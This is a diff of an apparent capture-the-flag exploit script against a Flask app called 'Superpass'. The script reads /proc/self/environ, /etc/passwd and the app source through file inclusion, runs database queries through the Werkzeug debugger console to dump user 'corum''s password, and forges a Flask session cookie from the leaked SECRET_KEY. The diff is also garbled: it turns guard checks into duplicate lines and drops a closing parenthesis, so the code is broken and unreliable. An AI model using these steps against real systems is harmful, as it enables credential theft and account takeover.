@@ -252,7 +252,7 @@ def main():
 
     environ = {}
     for entry in read_superpass_file("/proc/self/environ").split(b"\\x00"):
-        if b"=" in entry:
+    for entry in read_superpass_file("/proc/self/environ").split(b"\x00"):
             key, value = entry.split(b"=", 1)
             environ[key.decode("ascii", errors="ignore")] = value.decode("utf-8", errors="replace")
     username = next(
@@ -262,7 +262,7 @@ def main():
     if username is None:
         status_text = read_superpass_file("/proc/self/status").decode("utf-8", errors="replace")
         uid_match = re.search(r"^Uid:\\s+(\\d+)", status_text, re.MULTILINE)
-        assert uid_match, "Could not recover the debugger process UID"
+        uid_match = re.search(r"^Uid:\s+(\d+)", status_text, re.MULTILINE)
         uid = uid_match.group(1)
         passwd_text = read_superpass_file("/etc/passwd").decode("utf-8", errors="replace")
         username = next(
@@ -339,13 +339,13 @@ def main():
     db_name = db_uri.path.lstrip("/")
     db_code = (
         "import pymysql\\n"
+        "import pymysql\n"
         f"conn = pymysql.connect(host='127.0.0.1', port={db_uri.port or 3306}, "
-        f"user={db_user!r}, password={db_password!r}, database={db_name!r})\\n"
-        "cur = conn.cursor()\\n"
-        "cur.execute(\\"SELECT password FROM passwords WHERE username='corum' ORDER BY id LIMIT 1\\")\\n"
-        "print(cur.fetchone()[0])\\n"
+        f"user={db_user!r}, password={db_password!r}, database={db_name!r})\n"
+        "cur = conn.cursor()\n"
+        "cur.execute(\"SELECT password FROM passwords WHERE username='corum' ORDER BY id LIMIT 1\")\n"
+        "print(cur.fetchone()[0])\n"
         "conn.close()"
-    )
     debugger_db_result = session.get(
         http_root + "/console",
         headers=superpass_headers,
@@ -360,7 +360,7 @@ def main():
     debugger_corum_password = debugger_corum_match.group(0)
 
     secret_match = re.search(r'SECRET_KEY\\s*=\\s*"([^"]+)"', lfi.text)
-    assert secret_match, "Superpass application source did not disclose its configured session key"
+    secret_match = re.search(r'SECRET_KEY\s*=\s*"([^"]+)"', lfi.text)
     secret = secret_match.group(1)
 
     forged_cookie = sign_flask_session(secret, "2")
